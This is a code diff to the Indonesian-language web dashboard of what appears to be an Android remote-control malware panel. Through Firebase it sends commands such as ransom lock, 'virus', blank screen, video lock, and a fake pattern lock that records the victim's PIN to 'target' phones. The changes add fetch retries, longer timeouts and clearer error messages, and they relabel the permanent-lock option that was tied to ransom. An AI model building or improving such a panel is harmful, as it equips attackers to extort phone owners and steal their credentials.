@@ -188,7 +188,6 @@
 
   .hidden { display: none !important; }
 
-  /* Boot animation — dashboard fade-in berurutan setelah splash */
   [data-boot] { opacity: 0; transform: translateY(12px); }
   body.booted [data-boot] { animation: bootIn 0.5s ease forwards; }
   body.booted [data-boot]:nth-child(1) { animation-delay: 0.05s; }
@@ -201,7 +200,7 @@
 </head>
 <body class="min-h-screen">
 
-<!-- SPLASH VIDEO WITH AUDIO -->
+<!-- SPLASH -->
 <div id="splash">
   <video id="splash-video" autoplay playsinline
     src="https://www.image2url.com/r2/default/videos/1797738737087-2bd66afe-7c2e-4763-aadb-5115045f19c8.mp4"></video>
@@ -421,7 +420,7 @@
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Endpoint</span><span id="pf-url" class="font-mono text-[#1A0A0E] truncate max-w-[60%] text-right">—</span></div>
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Auth Mode</span><span id="pf-auth" class="text-[#1A0A0E]">—</span></div>
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Polling</span><span class="text-[#1A0A0E]">2 detik</span></div>
-        <div class="flex justify-between"><span class="text-[#8B1E2D]">Versi</span><span class="text-[#1A0A0E]">v11.0</span></div>
+        <div class="flex justify-between"><span class="text-[#8B1E2D]">Versi</span><span class="text-[#1A0A0E]">v11.1</span></div>
       </div>
     </div>
   </main>
@@ -575,7 +574,7 @@ const SEND_COOLDOWN_MS = 3000;
 let activeRespCmdId = null;
 let activeRespTimer = null;
 let activeRespDeadline = 0;
-const FB_FETCH_TIMEOUT_MS = 4000;
+const FB_FETCH_TIMEOUT_MS = 8000;
 const CMD_TIMEOUT_MS = 20000;
 
 const REFRESH_SVGS = {
@@ -591,9 +590,8 @@ function showRefreshOverlay(svgKey = 'default', text = 'Sedang refresh halaman..
   document.getElementById('refresh-text').textContent = text;
   document.getElementById('refresh-subtext').textContent = sub;
   document.getElementById('refresh-overlay').classList.add('show');
-  // Auto-hide safety 4s max
   clearTimeout(showRefreshOverlay._t);
-  showRefreshOverlay._t = setTimeout(() => hideRefreshOverlay(), 4000);
+  showRefreshOverlay._t = setTimeout(() => hideRefreshOverlay(), 10000);
 }
 function hideRefreshOverlay() {
   clearTimeout(showRefreshOverlay._t);
@@ -622,9 +620,9 @@ const TOGGLE_ITEMS = [
     prompt: 'url_min', cmdOn: '/weburl', cmdOff: '/stopweb', defaultMin: 5
   },
   {
-    id: 'videolock', title: 'Video Lock', desc: 'Kunci layar dengan video',
+    id: 'videolock', title: 'Video Lock', desc: 'Kunci layar dengan video raw',
     icon: `<svg viewBox="0 0 24 24"><polygon points="23 7 16 12 23 17 23 7"/><rect x="1" y="5" width="15" height="14" rx="2"/></svg>`,
-    prompt: 'minutes', cmdOn: '/videolock', cmdOff: '/stopvideo', defaultMin: 5, needsLocal: true
+    prompt: 'minutes', cmdOn: '/videolock', cmdOff: '/stopvideo', defaultMin: 5
   },
   {
     id: 'fakelock', title: 'Fake Lock', desc: 'Pattern lock palsu + rekam PIN',
@@ -763,37 +761,58 @@ async function fetchWithTimeout(url, opts, timeoutMs) {
     return r;
   } catch (e) {
     clearTimeout(tid);
-    throw e;
+    const reason = (e && e.name === 'AbortError')
+      ? 'timeout ' + (timeoutMs || FB_FETCH_TIMEOUT_MS) + 'ms'
+      : (e && e.message ? e.message : String(e));
+    const err = new Error('fetch ' + reason + ' → ' + url.replace(/https?:\/\/[^/]+\//, ''));
+    err.isTimeout = (e && e.name === 'AbortError');
+    throw err;
   }
 }
+async function fetchWithRetry(url, opts, timeoutMs, retries) {
+  const maxRetries = retries == null ? 1 : retries;
+  let lastErr;
+  for (let attempt = 0; attempt <= maxRetries; attempt++) {
+    try { return await fetchWithTimeout(url, opts, timeoutMs); }
+    catch (e) {
+      lastErr = e;
+      if (!e.isTimeout) throw e;
+      if (attempt < maxRetries) {
+        await new Promise(r => setTimeout(r, 600));
+        timeoutMs = (timeoutMs || FB_FETCH_TIMEOUT_MS) + 4000;
+      }
+    }
+  }
+  throw lastErr;
+}
 async function fbGet(path) {
-  const r = await fetchWithTimeout(fbUrl(path), {}, FB_FETCH_TIMEOUT_MS);
-  if (!r.ok) throw new Error('GET ' + r.status);
+  const r = await fetchWithRetry(fbUrl(path), {}, FB_FETCH_TIMEOUT_MS, 1);
+  if (!r.ok) throw new Error('GET ' + r.status + ' ' + path);
   const t = await r.text();
   if (!t || t === 'null') return null;
   return JSON.parse(t);
 }
 async function fbPost(path, data) {
-  const r = await fetchWithTimeout(fbUrl(path), {
+  const r = await fetchWithRetry(fbUrl(path), {
     method: 'POST',
     headers: { 'Content-Type': 'application/json' },
     body: JSON.stringify(data),
-  }, FB_FETCH_TIMEOUT_MS);
-  if (!r.ok) throw new Error('POST ' + r.status);
+  }, FB_FETCH_TIMEOUT_MS, 1);
+  if (!r.ok) throw new Error('POST ' + r.status + ' ' + path);
   return r.json();
 }
 async function fbPut(path, data) {
-  const r = await fetchWithTimeout(fbUrl(path), {
+  const r = await fetchWithRetry(fbUrl(path), {
     method: 'PUT',
     headers: { 'Content-Type': 'application/json' },
     body: JSON.stringify(data),
-  }, FB_FETCH_TIMEOUT_MS);
-  if (!r.ok) throw new Error('PUT ' + r.status);
+  }, FB_FETCH_TIMEOUT_MS, 1);
+  if (!r.ok) throw new Error('PUT ' + r.status + ' ' + path);
   return r.json();
 }
 async function fbDelete(path) {
-  const r = await fetchWithTimeout(fbUrl(path), { method: 'DELETE' }, FB_FETCH_TIMEOUT_MS);
-  if (!r.ok) throw new Error('DELETE ' + r.status);
+  const r = await fetchWithRetry(fbUrl(path), { method: 'DELETE' }, FB_FETCH_TIMEOUT_MS, 0);
+  if (!r.ok) throw new Error('DELETE ' + r.status + ' ' + path);
   return true;
 }
 
@@ -841,7 +860,6 @@ function hideSplash() {
   document.body.classList.add('booted');
 }
 
-// Autoplay: video unmuted by default (mute button to toggle). If autoplay blocked, click splash to play
 (function () {
   const v = document.getElementById('splash-video');
   v.muted = false;
@@ -1076,7 +1094,10 @@ async function loadDevices() {
     }
     devices = fresh;
     renderDeviceList();
-  } catch (e) { toast('Load gagal: ' + e.message, 'red'); }
+  } catch (e) {
+    const msg = e.isTimeout ? ('Timeout ' + (FB_FETCH_TIMEOUT_MS/1000) + 's — cek koneksi Firebase/HP target') : e.message;
+    toast('Load gagal: ' + msg, 'red');
+  }
 }
 function renderDeviceList() {
   const list = document.getElementById('device-list');
@@ -1146,7 +1167,9 @@ async function loadDashHome() {
       el.onclick = () => { setNav('list'); openDevice(d.id); };
       dashDevices.appendChild(el);
     });
-  } catch (e) {}
+  } catch (e) {
+    if (e.isTimeout) console.warn('Dash poll timeout');
+  }
 }
 
 function startHomePolling() {
@@ -1212,7 +1235,7 @@ function handleToggleClick(item) {
     if (isActive) {
       sendToggleCmd(item.cmdOff, '', item.id, item.title);
     } else {
-      openToggleDialog(item.title, 'Durasi (menit) · 0 = permanen (khusus ransom)', item.defaultMin, (val) => {
+      openToggleDialog(item.title, 'Durasi (menit) · 0 = permanen', item.defaultMin, (val) => {
         sendToggleCmd(item.cmdOn, val, item.id, item.title);
       });
     }
@@ -1322,10 +1345,8 @@ async function loadDeviceStatus() {
     document.getElementById('st-network').textContent = st.network || '—';
 
     const cmds = data.commands || {};
-    // Sync toggle status dari command pending/running
     const isPending = (t) => Object.values(cmds).some(c =>
       (c.type === t || c.type.startsWith(t)) && (c.status === 'pending' || c.status === 'running'));
-    const isPermanentRansom = data.commands && Object.values(cmds).some(c => c.type === '/ransom' && c.arg === 'lock 0');
     const activeNow = {
       blank: isPending('/blank'),
       virus: isPending('/virus'),
